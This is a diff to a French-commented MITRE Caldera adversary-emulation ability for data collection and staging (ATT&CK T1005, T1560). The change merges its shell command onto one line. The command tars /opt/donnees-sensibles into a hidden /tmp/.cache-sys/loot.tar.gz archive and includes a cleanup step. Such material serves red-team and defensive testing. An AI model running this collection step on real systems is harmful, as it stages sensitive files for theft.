@@ -1,5 +1,6 @@
 # Capacité Caldera — Collecte et archivage des données (ATT&CK T1005 + T1560).
 # Rassemble les fichiers sensibles dans une archive de transit cachée.
+# NB : commande sur UNE seule ligne (Caldera supprime les sauts de ligne).
 - id: a89ba754-b009-408b-b27e-8a6d17c16c9a
   name: Collecte et archivage des données
   description: Compresse les données sensibles dans une archive de transit (staging).
@@ -10,9 +11,7 @@
   platforms:
     linux:
       sh:
-        command: |
-          mkdir -p /tmp/.cache-sys
-          tar czf /tmp/.cache-sys/loot.tar.gz -C / opt/donnees-sensibles 2>/dev/null
-          ls -l /tmp/.cache-sys/loot.tar.gz
-        cleanup: |
+        command: |-
+          mkdir -p /tmp/.cache-sys && tar czf /tmp/.cache-sys/loot.tar.gz -C / opt/donnees-sensibles 2>/dev/null && ls -l /tmp/.cache-sys/loot.tar.gz
+        cleanup: |-
           rm -rf /tmp/.cache-sys
